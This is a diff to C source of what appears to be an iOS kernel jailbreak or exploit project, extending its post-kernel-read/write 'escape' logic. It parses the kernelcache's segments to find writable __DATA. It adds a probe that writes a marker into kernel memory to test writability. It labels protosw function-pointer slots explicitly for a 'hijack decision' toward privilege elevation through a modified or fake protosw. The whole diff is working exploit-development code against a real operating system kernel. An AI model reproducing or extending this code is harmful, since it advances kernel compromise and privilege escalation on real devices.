@@ -1590,7 +1590,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "ksym-14"
+#define SWORDLAB_ESCAPE_BUILD "linkedit-15"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1768,6 +1768,8 @@ typedef struct {
     uint32_t strsize;
     uint32_t nsegs;
     int sorted;             /* sampled: n_value increases with index */
+    uint64_t data_vm;       /* the kernelcache's writable __DATA segment, if found */
+    uint64_t data_size;
 } sword_kimage;
 
 static sword_kimage g_kimage;
@@ -1847,11 +1849,15 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
     }
 
     uint32_t symoff = 0, nsyms = 0, stroff = 0, strsize = 0;
+    // ncmds on this device is 25 and most of them are LC_SEGMENT_64. The first version of
+    // this code held 16 and stopped counting, which silently dropped __LINKEDIT - the one
+    // segment needed to resolve symbols - and produced "not covered by any mapped segment".
     struct {
         uint64_t vm, file, size;
         char name[20];
-    } seg[16];
+    } seg[48];
     uint32_t nseg = 0;
+    uint32_t nseg_dropped = 0;
     uint64_t cmd = base + 32;
     uint64_t cmd_end = base + 32 + g_kimage.sizeofcmds;
 
@@ -1865,7 +1871,12 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
                           "kimage: command %u has size %u, stopping the walk\n", i, lsize);
             break;
         }
-        if (ltype == SWORD_LC_SEGMENT_64 && nseg < 16) {
+        if (ltype == SWORD_LC_SEGMENT_64) {
+            if (nseg >= 48) {
+                nseg_dropped++;
+                cmd += lsize;
+                continue;
+            }
             uint64_t vm = 0, file = 0, fsize = 0;
             if (image_read(cmd + 24, &vm, 8) == 0 && image_read(cmd + 40, &file, 8) == 0 &&
                 image_read(cmd + 48, &fsize, 8) == 0) {
@@ -1887,13 +1898,20 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
     }
     g_kimage.nsegs = nseg;
     report_append(report, report_size,
-                  "kimage: MH_MAGIC_64 cputype=%u subtype=%u ncmds=%u segments=%u\n",
-                  g_kimage.cputype, g_kimage.cpusubtype, g_kimage.ncmds, nseg);
+                  "kimage: MH_MAGIC_64 cputype=%#x subtype=%u (CPU_TYPE_ARM64=%#x) "
+                  "ncmds=%u segments=%u segments_dropped=%u\n",
+                  g_kimage.cputype, g_kimage.cpusubtype, CPU_TYPE_ARM64, g_kimage.ncmds,
+                  nseg, nseg_dropped);
     for (uint32_t i = 0; i < nseg; i++) {
         report_append(report, report_size,
-                      "  segment %-17s vm=%#llx file=%#llx size=%#llx\n", seg[i].name,
-                      (unsigned long long)seg[i].vm, (unsigned long long)seg[i].file,
-                      (unsigned long long)seg[i].size);
+                      "  segment %-17s vm=%#llx (+%#llx) file=%#llx size=%#llx\n",
+                      seg[i].name, (unsigned long long)seg[i].vm,
+                      (unsigned long long)(seg[i].vm - base),
+                      (unsigned long long)seg[i].file, (unsigned long long)seg[i].size);
+        if (strcmp(seg[i].name, "__DATA") == 0 && seg[i].size >= 0x40) {
+            g_kimage.data_vm = seg[i].vm;
+            g_kimage.data_size = seg[i].size;
+        }
     }
     if (symoff == 0 || nsyms == 0 || stroff == 0 || strsize == 0) {
         report_append(report, report_size, "kimage: no usable LC_SYMTAB\n");
@@ -2030,7 +2048,6 @@ static void describe_pointer(const char *where, uint64_t at, uint64_t value,
                              uint64_t kbase, uint64_t text_lo, uint64_t *last_code,
                              char *report, size_t report_size)
 {
-    (void)at;
     (void)text_lo;
     if (value < kbase) {
         return;
@@ -2048,9 +2065,20 @@ static void describe_pointer(const char *where, uint64_t at, uint64_t value,
 
     // Two instruction words, not one, so a gadget candidate such as "str x8, [x0]; ret"
     // can be recognized from the log without another round trip to the device.
+    // The offset of the slot is printed as well as the value it holds. Without it the
+    // protosw dump says "some member points at code" but cannot say which member, which is
+    // the one thing the hijack decision needs.
+    // Callers that know the slot pass it inside `where` and set `at` to 0; `at` is kept
+    // only so a future caller can point the label at a field address.
+    char slot[40];
+    if (at) {
+        snprintf(slot, sizeof(slot), "%s@%#llx", where, (unsigned long long)at);
+    } else {
+        snprintf(slot, sizeof(slot), "%s", where);
+    }
     if (sym) {
         report_append(report, report_size,
-                      "  %-16s %#llx (kernel +%#llx) %08x %08x  %s%s  = %s+%#llx\n", where,
+                      "  %-26s -> %#llx (+%#llx) %08x %08x  %s%s  = %s+%#llx\n", slot,
                       (unsigned long long)value, (unsigned long long)(value - kbase),
                       insn[0], insn[1],
                       cls_name ? cls_name : "no class claim",
@@ -2058,7 +2086,7 @@ static void describe_pointer(const char *where, uint64_t at, uint64_t value,
                       (unsigned long long)delta);
     } else {
         report_append(report, report_size,
-                      "  %-16s %#llx (kernel +%#llx) %08x %08x  %s%s  (unnamed)\n", where,
+                      "  %-26s -> %#llx (+%#llx) %08x %08x  %s%s  (unnamed)\n", slot,
                       (unsigned long long)value, (unsigned long long)(value - kbase),
                       insn[0], insn[1],
                       cls_name ? cls_name : "no class claim",
@@ -2079,6 +2107,97 @@ static void describe_pointer(const char *where, uint64_t at, uint64_t value,
 // something of our choosing. Every step of that needs to know what a pointer currently
 // points at, and all of this is read-only against kernel image memory.
 
+/*
+ * Can this transport's copies store into the kernelcache's writable data segment?
+ *
+ * This is the question that splits the remaining elevation routes. If kernel __DATA can be
+ * written, then the protosw this log shows at so_proto (+0x84bc20, inside __DATA per the
+ * segment table) can be edited directly and Dopamine's kcall-shaped route becomes available
+ * on this transport. If it cannot, the only remaining option is a fake protosw planted in
+ * memory already proven writable.
+ *
+ * The probe deliberately avoids every live field: it targets the last 32 bytes of __DATA and
+ * writes only if that window currently reads as all zeroes, so nothing that any code path
+ * uses is modified even temporarily; the marker is then put back. A permission refusal comes
+ * back as EFAULT, as it did for the credential zone. The remaining hazard is a store to a
+ * page mapped read-only, which would fault in kernel context - so the probe runs only when
+ * the segment table itself says this memory is the writable __DATA segment, and the window
+ * has been read back as zeroes first.
+ */
+static void probe_image_data_write(uint64_t kbase, char *report, size_t report_size)
+{
+    if (!g_kimage.data_vm || g_kimage.data_size < 0x40) {
+        report_append(report, report_size,
+                      "image write probe: skipped, no __DATA segment in the table\n");
+        return;
+    }
+
+    for (int attempt = 0; attempt < 2; attempt++) {
+        uint64_t at = g_kimage.data_vm + g_kimage.data_size - 0x20 - (uint64_t)attempt * 0x20;
+        uint8_t win[TRANSPORT_WINDOW];
+        memset(win, 1, sizeof(win));
+        if (image_read(at, win, sizeof(win)) != 0) {
+            report_append(report, report_size,
+                          "image write probe: %#llx (kernel +%#llx) unreadable\n",
+                          (unsigned long long)at, (unsigned long long)(at - kbase));
+            continue;
+        }
+        int all_zero = 1;
+        for (size_t i = 0; i < sizeof(win); i++) {
+            if (win[i] != 0) {
+                all_zero = 0;
+                break;
+            }
+        }
+        if (!all_zero) {
+            report_append(report, report_size,
+                          "image write probe: %#llx is not zero-filled, trying the window "
+                          "before it\n", (unsigned long long)at);
+            continue;
+        }
+
+        const uint64_t marker = 0x4b52574d41524b21ULL; /* "KWRMARAK" */
+        int rc = sword_kwrite_bounded(at, &marker, sizeof(marker), at, sizeof(win));
+        int err = g_last_write_errno;
+        uint64_t back = 0;
+        image_read(at, &back, sizeof(back));
+
+        if (back == marker) {
+            report_append(report, report_size,
+                          "image write probe: %#llx (kernel +%#llx) 0 -> %#llx rc=%d "
+                          "errno=%d, read back %#llx -> KERNEL IMAGE __DATA IS WRITABLE\n",
+                          (unsigned long long)at, (unsigned long long)(at - kbase),
+                          (unsigned long long)marker, rc, err,
+                          (unsigned long long)back);
+            const uint64_t zero = 0;
+            if (sword_kwrite_bounded(at, &zero, sizeof(zero), at, sizeof(win)) == 0) {
+                uint64_t restored = 1;
+                image_read(at, &restored, sizeof(restored));
+                report_append(report, report_size,
+                              "  restored to 0, read back %#llx%s\n",
+                              (unsigned long long)restored,
+                              restored == 0 ? " (clean)" : " (NOT RESTORED - investigate)");
+            } else {
+                report_append(report, report_size,
+                              "  restore FAILED errno=%d - the marker is still in kernel "
+                              "__DATA tail\n", g_last_write_errno);
+            }
+        } else {
+            report_append(report, report_size,
+                          "image write probe: %#llx (kernel +%#llx) refused or lost: rc=%d "
+                          "errno=%d (%s), read back %#llx -> kernel image is NOT writable "
+                          "through this copy path\n",
+                          (unsigned long long)at, (unsigned long long)(at - kbase), rc, err,
+                          err ? strerror(err) : "none", (unsigned long long)back);
+        }
+        return;
+    }
+
+    report_append(report, report_size,
+                  "image write probe: no zero-filled window found at the end of __DATA, "
+                  "so nothing was written\n");
+}
+
 static void dump_protosw(char *report, size_t report_size)
 {
     uint64_t kbase = 0, kslide = 0;
@@ -2088,9 +2207,10 @@ static void dump_protosw(char *report, size_t report_size)
         return;
     }
 
-    if (!g_kimage.parsed) {
+    if (!g_kimage.data_vm) {
         kimage_parse(kbase, report, report_size);
     }
+    probe_image_data_write(kbase, report, report_size);
 
     uint64_t proto = 0;
     if (sword_read64_obj(g_krw_socket_kaddr + g_offsets.socket_proto, &proto,
@@ -2119,15 +2239,19 @@ static void dump_protosw(char *report, size_t report_size)
     // half of it; the whole table is read so the entry points can be named.
     for (uint64_t off = 0; off < 0x100; off += 8) {
         uint64_t v = 0;
+        char slot[24];
+        snprintf(slot, sizeof(slot), "proto+%#04llx", (unsigned long long)off);
         if (sword_read64_obj(proto + off, &v, proto, 0x100) != 0) {
-            report_append(report, report_size, "  +%02llx unreadable\n",
-                          (unsigned long long)off);
+            report_append(report, report_size, "  %s unreadable\n", slot);
             break;
         }
         v = UNSIGN_PTR(v);
+        if (v == 0) {
+            report_append(report, report_size, "  %-26s -> NULL\n", slot);
+            continue;
+        }
         if (v >= kbase && v < kbase + 0x10000000ULL) {
-            describe_pointer("pr_field", proto + off, v, kbase, text_lo, NULL, report,
-                             report_size);
+            describe_pointer(slot, 0, v, kbase, text_lo, NULL, report, report_size);
         }
     }
 
@@ -2147,7 +2271,7 @@ static void dump_protosw(char *report, size_t report_size)
         char name[32];
         snprintf(name, sizeof(name), "socket+%#llx", (unsigned long long)sockets[i]);
         if (v >= kbase && v < kbase + 0x10000000ULL) {
-            describe_pointer(name, v, v, kbase, text_lo, NULL, report, report_size);
+            describe_pointer(name, 0, v, kbase, text_lo, NULL, report, report_size);
         }
     }
     report_append(report, report_size, "--- end protosw dump ---\n");
